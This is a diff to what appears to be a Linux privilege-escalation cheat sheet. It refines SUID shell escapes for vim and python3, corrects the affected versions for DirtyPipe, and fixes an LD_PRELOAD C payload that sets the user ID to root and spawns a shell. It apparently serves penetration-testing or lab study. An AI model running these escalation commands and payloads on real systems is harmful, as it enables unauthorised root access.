@@ -76,7 +76,7 @@ find / -perm -u=s -type f -exec ls -la {} \; 2>/dev/null
 find . -exec /bin/sh -p \;
 
 # If vim is SUID
-vim -c ':!/bin/sh'
+vim -c ':py3 import os; os.execl("/bin/sh", "sh", "-p")'   # :!/bin/sh would drop the SUID euid
 
 # If python3 is SUID
 python3 -c 'import os; os.execl("/bin/sh", "sh", "-p")'
@@ -337,7 +337,7 @@ cat /proc/version
 ### DirtyPipe -- CVE-2022-0847
 
 ```bash
-# Affects Linux kernel 5.8 through 5.16.10, 5.15.25, 5.10.102
+# Affects Linux kernel 5.8 up to (not including) 5.16.11, 5.15.25 and 5.10.102
 # Overwrites read-only files by splicing into page cache
 
 # Compile the exploit
@@ -423,11 +423,13 @@ When sudo preserves `env_keep += LD_PRELOAD` or `env_keep += LD_LIBRARY_PATH`, y
 
 ```c
 // preload.c -- compile and load via sudo
+#define _GNU_SOURCE
 #include <stdio.h>
 #include <sys/types.h>
 #include <stdlib.h>
+#include <unistd.h>
 
-void _init() {
+void _init() {   /* needs -nostartfiles; the LD_LIBRARY_PATH variant should use __attribute__((constructor)) instead */
     unsetenv("LD_PRELOAD");
     setresuid(0, 0, 0);
     system("/bin/bash -p");
